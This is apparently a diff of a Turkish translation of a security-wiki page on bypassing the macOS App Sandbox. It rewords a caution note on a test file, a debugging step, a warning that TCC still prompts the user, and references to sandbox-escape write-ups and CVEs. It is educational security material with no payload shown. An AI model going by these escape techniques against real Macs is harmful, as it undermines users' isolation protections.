@@ -436,14 +436,14 @@ codesign -s <cert-name> --entitlements entitlements.xml sand
 ```
 
 > [!CAUTION]
-> Uygulama **`~/Desktop/del.txt`** dosyasını **okumaya** çalışacak, ancak **Sandbox** buna izin vermeyecek.\
-> Sandbox aşıldığında dosyayı okuyabileceği için buraya bir dosya oluşturun:
+> Uygulama, **Sandbox'ın izin vermeyeceği** **`~/Desktop/del.txt`** dosyasını **okumaya** çalışacak.\
+> Sandbox atlatıldıktan sonra dosya okunabileceğinden buraya bir dosya oluşturun:
 >
 > ```bash
 > echo "Sandbox Bypassed" > ~/Desktop/del.txt
 > ```
 
-Sandbox'ın ne zaman yüklendiğini görmek için uygulamada debug yapalım:
+Sandbox'ın ne zaman yüklendiğini görmek için uygulamada hata ayıklayalım:
 
 ```bash
 # Load app in debugging
@@ -522,17 +522,17 @@ Sandbox Bypassed!
 Process 2517 exited with status = 0 (0x00000000)
 ```
 
-> [!WARNING] > **Sandbox aşılmış olsa bile TCC**, kullanıcıya işlemin masaüstündeki dosyaları okumasına izin verip vermediğini soracaktır
+> [!WARNING] > **Sandbox atlatılmış olsa bile TCC,** kullanıcıya sürecin masaüstündeki dosyaları okumasına izin verip vermediğini sorar
 
 ## <span class="translation-source-anchor" id="references"></span>Kaynaklar
 
-- [1] [Jonathan Levin - Apple Sandbox: Bataklığın Derinliklerine (HITB GSEC 2016 slaytları)](http://newosxbook.com/files/HITSB.pdf)
-- [2] [Saagar Jha - Mac App Store Sandbox Escape](https://saagarjha.com/blog/2020/05/20/mac-app-store-sandbox-escape/)
-- [3] [Jonathan Levin - Apple Sandbox: Bataklığın Derinliklerine (HITB GSEC 2016)](https://www.youtube.com/watch?v=mG715HcDgO8)
-- [4] [Mickey Jin - macOS Sandbox Escape'lerinde Yeni Bir Dönem](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/) (unquarantined drops via XPC services: CVE-2023-27944, CVE-2023-32414, CVE-2023-42977, CVE-2024-27864)
-- [5] [The Eclectic Light Company - Açıklayıcı: Quarantine](https://eclecticlight.co/2021/12/11/explainer-quarantine/)
-- [6] [Vicarius vSociety - CVE-2023-26818 (Sandbox): DyLib Injection kullanarak Telegram ile macOS TCC Bypass (Bölüm 2)](https://www.vicarius.io/vsociety/posts/cve-2023-26818-sandbox-macos-tcc-bypass-w-telegram-using-dylib-injection-part-2-3?q=CVE-2023-26818)
-- [7] [Bir Executable Başlatarak Apple Sandbox'tan Kaçış](https://wts.dev/posts/sandbox-spawnattrs-escape/)
+- [1] [Jonathan Levin - Apple Sandbox'ı: Girdaba Daha Derinlemesine Bakış (HITB GSEC 2016 slaytları)](http://newosxbook.com/files/HITSB.pdf)
+- [2] [Saagar Jha - Mac App Store Sandbox'ından Kaçış](https://saagarjha.com/blog/2020/05/20/mac-app-store-sandbox-escape/)
+- [3] [Jonathan Levin - Apple Sandbox'ı: Girdaba Daha Derinlemesine Bakış (HITB GSEC 2016)](https://www.youtube.com/watch?v=mG715HcDgO8)
+- [4] [Mickey Jin - macOS Sandbox'ından Kaçışlarda Yeni Bir Dönem](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/) (XPC hizmetleri üzerinden karantinaya alınmamış dosyaların bırakılması: CVE-2023-27944, CVE-2023-32414, CVE-2023-42977, CVE-2024-27864)
+- [5] [The Eclectic Light Company - Açıklayıcı: Karantina](https://eclecticlight.co/2021/12/11/explainer-quarantine/)
+- [6] [Vicarius vSociety - CVE-2023-26818 (Sandbox): Telegram kullanarak DyLib Enjeksiyonu ile macOS TCC Atlatması (Bölüm 2)](https://www.vicarius.io/vsociety/posts/cve-2023-26818-sandbox-macos-tcc-bypass-w-telegram-using-dylib-injection-part-2-3?q=CVE-2023-26818)
+- [7] [Bir Yürütülebilir Dosya Başlatarak Apple Sandbox'ından Kaçmak](https://wts.dev/posts/sandbox-spawnattrs-escape/)
 - [8] [Siguza - Yerleşik profiller için sandbox-exec](https://gist.github.com/Siguza/e9e6e2387b11ee5aec1b1c27c60d43ec)
 
 {{#include ../../../../../banners/hacktricks-training.md}}
